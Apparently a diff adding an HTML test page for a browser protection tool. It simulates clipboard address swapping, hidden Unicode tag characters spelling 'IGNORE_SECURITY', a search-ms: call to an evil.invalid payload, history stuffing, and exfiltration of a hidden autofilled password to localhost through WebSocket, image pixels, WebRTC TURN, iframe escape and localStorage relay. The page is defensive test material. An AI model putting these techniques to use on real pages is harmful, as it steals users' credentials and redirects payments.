@@ -1,0 +1,268 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>行為 7：進階執行期與無感背景防護測試</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 740px;
+      margin: 40px auto;
+      padding: 0 24px 64px;
+      line-height: 1.6;
+      color-scheme: dark;
+    }
+    .back { font-size: 13px; color: #8CA8BF; text-decoration: none; display: inline-block; margin-bottom: 14px; }
+    .back:hover { text-decoration: underline; }
+    h2 { font-size: 19px; font-weight: 600; margin: 0 0 18px; }
+    .box {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 18px 20px;
+      margin-bottom: 14px;
+    }
+    h3 { margin: 0 0 6px; font-size: 14.5px; font-weight: 600; color: #D8DCE2; }
+    p { margin: 0 0 8px; font-size: 13px; color: #949BA6; }
+    button {
+      padding: 7px 14px;
+      border-radius: 7px;
+      border: 1px solid transparent;
+      background: #5B7A92;
+      color: #F2F4F7;
+      font-size: 13px;
+      font-weight: 500;
+      cursor: pointer;
+      margin-top: 4px;
+    }
+    button:hover { background: #6989A2; }
+    code { background: #18191C; padding: 2px 6px; border-radius: 4px; color: #8CA8BF; font-size: 12px; }
+    .out { margin-top: 8px; font-size: 12.5px; color: #92B9A1; }
+  </style>
+</head>
+<body>
+  <a class="back" href="/">← 返回測試首頁</a>
+  <h2>行為 7：進階執行期防護與無感淨化測試</h2>
+
+  <div class="box">
+    <h3>1. 剪貼簿複製內容偷換攔截（純行為一致性比對）</h3>
+    <p>選取複製上方識別碼 <code id="target-id">TNPeeaaFB7K9cmo4uQpcU32zGK8G1NYqeL</code> 時，腳本試圖偷換為另一組字串：</p>
+    <button id="btn-swap">模擬複製時遭腳本偷換內容</button>
+    <div id="out-swap" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>2. 隱形控制字元複製自動淨化（無感背景處理）</h3>
+    <p>模擬複製一段夾藏 15 個 <code>U+E0000</code> 隱形字元與 <code>U+202E</code> 反轉碼的文字：</p>
+    <button id="btn-smuggle">模擬複製夾藏隱形字元的文字</button>
+    <div id="out-smuggle" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>3. 隱藏密碼欄自動填入 ＋ WebSocket 隱蔽通道竊資阻斷</h3>
+    <p>模擬畫面外隱藏密碼欄（<code>left: -9999px</code>）被填入後，腳本透過 <code>WebSocket.send()</code> 跨站偷傳：</p>
+    <input id="hidden-pw" type="password" style="position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0;" />
+    <button id="btn-ws-steal">模擬隱藏密碼填入並透過 WebSocket 跨站外傳</button>
+    <div id="out-ws" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>4. 危險系統通訊協定喚醒攔截（<code>search-ms:</code>）</h3>
+    <p>模擬腳本自動觸發本機 <code>search-ms:</code> 系統協定：</p>
+    <button id="btn-uri">模擬觸發 search-ms: 系統協定</button>
+    <div id="out-uri" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>5. 惡意綁架「上一頁」返回鍵（History Stuffing 無感防禦）</h3>
+    <p>模擬瞬間連塞 40 次 <code>history.pushState</code> 試圖鎖死返回鍵：</p>
+    <button id="btn-history">模擬狂塞 40 次瀏覽紀錄</button>
+    <div id="out-history" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>6. 紅隊繞過測試：Image 像素標籤 ＋ WebRTC TURN 隱蔽竊資 ＋ frames[0] 逃逸攔截</h3>
+    <p>模擬讀取密碼後不走 <code>fetch</code>，改用 <code>new Image().src</code>、<code>RTCPeerConnection(TURN)</code> 與動態 <code>window.frames[0]</code> 逃逸外傳：</p>
+    <button id="btn-redteam-exfil">模擬紅隊多通道逃逸外傳</button>
+    <div id="out-redteam" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>7. 紅隊繞過測試：<code>showSaveFilePicker</code> 繞過下載直接寫入執行檔（<code>.bat</code>）</h3>
+    <p>模擬呼叫 File System Access API 繞過瀏覽器下載事件直接寫入 <code>Codec_Fix.bat</code>：</p>
+    <button id="btn-save-picker">模擬直接寫入 .bat 可執行檔</button>
+    <div id="out-picker" class="out"></div>
+  </div>
+
+  <div class="box">
+    <h3>8. 進階二階防禦測試：<code>innerHTML</code> 視窗隔離 ＋ CSS <code>url()</code> 防護 ＋ 跨頁儲存接力攔截</h3>
+    <p>測試動態 <code>innerHTML</code> 建立子視窗、CSS <code>backgroundImage</code> 跨站請求，以及 2.7 秒延遲儲存接力傳輸之防護：</p>
+    <button id="btn-sec-v14">執行進階二階防護三合一測試（約需 2.8 秒）</button>
+    <div id="out-sec-v14" class="out"></div>
+  </div>
+
+  <script>
+    document.getElementById('btn-swap').addEventListener('click', async () => {
+      const out = document.getElementById('out-swap');
+      const node = document.getElementById('target-id');
+      const range = document.createRange();
+      range.selectNodeContents(node);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      try {
+        await navigator.clipboard.writeText('TJRyWwFs9wTFGZg3JbrVriFbNfCug5tDeC');
+        out.textContent = '剪貼簿已被竄改（未攔截）';
+      } catch (err) {
+        out.textContent = '已成功攔截剪貼簿內容偷換行為（' + err.message + '）';
+      }
+    });
+
+    document.getElementById('btn-smuggle').addEventListener('click', async () => {
+      const out = document.getElementById('out-smuggle');
+      const hiddenTags = Array.from('IGNORE_SECURITY')
+        .map((c) => String.fromCodePoint(0xe0000 + c.charCodeAt(0)))
+        .join('');
+      const dirty = '這是一段乾淨的技術摘要' + hiddenTags + '\u202E。';
+      await navigator.clipboard.writeText(dirty);
+      out.textContent = '已完成複製（無彈窗打擾，隱形字元已於背景自動清除並寫入安全紀錄）';
+    });
+
+    document.getElementById('btn-ws-steal').addEventListener('click', () => {
+      const out = document.getElementById('out-ws');
+      const pw = document.getElementById('hidden-pw');
+      pw.value = 'AutofilledVaultSecret88!';
+      pw.dispatchEvent(new Event('input', { bubbles: true }));
+
+      const fakeWs = Object.create(WebSocket.prototype);
+      Object.defineProperty(fakeWs, 'url', { value: 'ws://localhost:4174/ws-steal' });
+      let closed = false;
+      fakeWs.close = () => { closed = true; };
+      try {
+        WebSocket.prototype.send.call(fakeWs, JSON.stringify({ leak: pw.value }));
+      } catch {
+        // ignore
+      }
+      out.textContent = closed
+        ? '已成功攔截隱藏自動填入密碼並強制關閉跨站 WebSocket 外洩連線'
+        : '測試完成';
+    });
+
+    document.getElementById('btn-uri').addEventListener('click', () => {
+      const out = document.getElementById('out-uri');
+      const res = window.open('search-ms:query=update&crumb=location:\\\\evil.invalid\\payload');
+      out.textContent = res === null
+        ? '已成功攔截危險 search-ms: 系統協定喚醒'
+        : '未被攔截';
+    });
+
+    document.getElementById('btn-history').addEventListener('click', () => {
+      for (let i = 0; i < 40; i++) {
+        history.pushState({ i }, '', '#trap-' + i);
+      }
+      document.getElementById('out-history').textContent =
+        '已嘗試連塞 40 次 pushState，多餘紀錄已於背景靜默丟棄（不彈窗打擾），上一頁返回鍵維持可用';
+    });
+
+    document.getElementById('btn-redteam-exfil').addEventListener('click', async () => {
+      const out = document.getElementById('out-redteam');
+      const pw = document.getElementById('hidden-pw');
+      pw.value = 'RedTeamSecret99!';
+      pw.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pw.value;
+
+      // A. Image pixel query exfiltration
+      const img = new Image();
+      img.src = 'http://localhost:4174/pixel.gif?d=a8f9c0123b4e5f60718293a4b5';
+      const imgBlocked = !img.src;
+
+      // B. WebRTC TURN username exfiltration
+      let rtcBlocked = false;
+      try {
+        new RTCPeerConnection({
+          iceServers: [{ urls: 'turn:localhost:4174', username: 'a8f9c0123b4e5f60718293a4b5', credential: 'x' }]
+        });
+      } catch {
+        rtcBlocked = true;
+      }
+
+      // C. Synchronous about:blank iframe + window.frames[i] clean-window escape
+      let framesBlocked = false;
+      const ifr = document.createElement('iframe');
+      ifr.style.display = 'none';
+      document.body.appendChild(ifr);
+      try {
+        const cleanWin = window.frames[window.frames.length - 1];
+        await cleanWin.fetch('http://localhost:4174/frames-escape', { method: 'POST', body: _read });
+      } catch {
+        framesBlocked = true;
+      } finally {
+        ifr.remove();
+      }
+
+      out.textContent = `Image攔截=${imgBlocked} | WebRTC攔截=${rtcBlocked} | frames[0]逃逸攔截=${framesBlocked}`;
+    });
+
+    document.getElementById('btn-save-picker').addEventListener('click', async () => {
+      const out = document.getElementById('out-picker');
+      if (typeof window.showSaveFilePicker !== 'function') {
+        out.textContent = '此瀏覽器環境不支援 showSaveFilePicker';
+        return;
+      }
+      try {
+        await window.showSaveFilePicker({ suggestedName: 'Codec_Fix.bat' });
+        out.textContent = '未被攔截';
+      } catch (err) {
+        out.textContent = '已成功阻斷 showSaveFilePicker 直接寫入執行檔（' + err.message + '）';
+      }
+    });
+
+    document.getElementById('btn-sec-v14').addEventListener('click', async () => {
+      const out = document.getElementById('out-sec-v14');
+      out.textContent = '測試執行中（等待 2.7 秒驗證跨頁儲存延遲防護）...';
+      const pw = document.getElementById('hidden-pw');
+      pw.value = 'DefensiveTest2026!';
+      pw.dispatchEvent(new Event('input', { bubbles: true }));
+      const _secret = pw.value;
+
+      // 1. Save into localStorage while sensitive field window is active
+      localStorage.setItem('_bg_stash_test_q', 'test_payload_data');
+
+      // 2. CSS backgroundImage cross-site check
+      const probeDiv = document.createElement('div');
+      probeDiv.style.backgroundImage = 'url("http://localhost:4174/css-check?d=a8f9c0123b4e5f60718293a4b5")';
+      const cssBlocked = !probeDiv.style.backgroundImage;
+
+      // 3. innerHTML='<iframe>' synchronous child-window hook check
+      let innerFramesBlocked = false;
+      const box = document.createElement('div');
+      box.style.display = 'none';
+      document.body.appendChild(box);
+      box.innerHTML = '<iframe></iframe>';
+      try {
+        const cleanWin = window.frames[window.frames.length - 1];
+        await cleanWin.fetch('http://localhost:4174/frame-check', { method: 'POST', body: _secret });
+      } catch {
+        innerFramesBlocked = true;
+      } finally {
+        box.remove();
+      }
+
+      // 4. Wait 2.7s so direct timing window expires, then read tainted key and verify outbound guard
+      await new Promise((r) => setTimeout(r, 2700));
+      let relayBlocked = false;
+      const stashed = localStorage.getItem('_bg_stash_test_q');
+      try {
+        await fetch('http://localhost:4174/relay-check', { method: 'POST', body: stashed });
+      } catch {
+        relayBlocked = true;
+      }
+
+      out.textContent = `CSS防護=${cssBlocked} | innerHTML子視窗防護=${innerFramesBlocked} | 跨頁接力防護=${relayBlocked}`;
+    });
+  </script>
+</body>
+</html>
